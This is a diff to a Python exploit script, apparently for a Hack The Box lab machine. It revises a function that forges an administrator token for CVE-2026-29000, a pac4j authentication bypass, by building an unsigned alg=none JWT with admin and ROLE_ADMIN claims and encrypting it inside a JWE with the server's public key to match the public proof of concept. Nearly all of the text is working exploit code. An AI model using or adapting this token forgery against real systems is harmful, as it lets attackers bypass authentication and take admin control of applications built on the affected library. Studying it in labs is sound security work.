@@ -1,4 +1,5 @@
 #!/usr/bin/env python3
+import base64
 import json
 import os
 import shutil
@@ -10,7 +11,7 @@ from pathlib import Path
 
 import paramiko
 import requests
-from jwcrypto import jwk, jwe, jwt
+from jwcrypto import jwk, jwt
 
 TARGET = os.environ.get("TARGET", "http://127.0.0.1:8080").rstrip("/")
 SSH_HOST = os.environ.get("SSH_HOST", "127.0.0.1")
@@ -60,27 +61,35 @@ def forge_admin_token():
     public_key = jwk.JWK(**key_data)
     now = datetime.now(timezone.utc)
     claims = {
-        "sub": "0xdf",
+        "sub": "admin",
         "role": "ROLE_ADMIN",
         "iss": "principal-platform",
         "iat": int(now.timestamp()),
         "exp": int((now + timedelta(hours=24)).timestamp()),
     }
 
-    # CVE-2026-29000: construct an unsigned compact PlainJWT (alg=none),
-    # then encrypt that serialized JWT as the plaintext of the outer JWE.
-    # This mirrors the original HTB exploit path and the pac4j advisory PoC.
-    plain_jwt = jwt.JWT(
-        header={"alg": "none"},
-        claims=json.dumps(claims, separators=(",", ":")),
+    # Match the public PoC's exact token shape: an unsigned compact PlainJWT
+    # (alg=none, empty signature) becomes the claims string of the outer JWE.
+    def b64url(value):
+        if isinstance(value, str):
+            value = value.encode()
+        return base64.urlsafe_b64encode(value).rstrip(b"=").decode("ascii")
+
+    inner = ".".join((
+        b64url(json.dumps({"alg": "none"})),
+        b64url(json.dumps(claims)),
+        "",
+    ))
+    encrypted = jwt.JWT(
+        header={
+            "alg": "RSA-OAEP-256",
+            "enc": "A128GCM",
+            "cty": "JWT",
+        },
+        claims=inner,
     )
-    inner = plain_jwt.serialize()
-    encrypted = jwe.JWE(
-        plaintext=inner.encode(),
-        protected=json.dumps({"alg": "RSA-OAEP-256", "enc": "A256GCM"}),
-        recipient=public_key,
-    )
-    return encrypted.serialize(compact=True)
+    encrypted.make_encrypted_token(public_key)
+    return encrypted.serialize()
 
 
 def check_public_business():
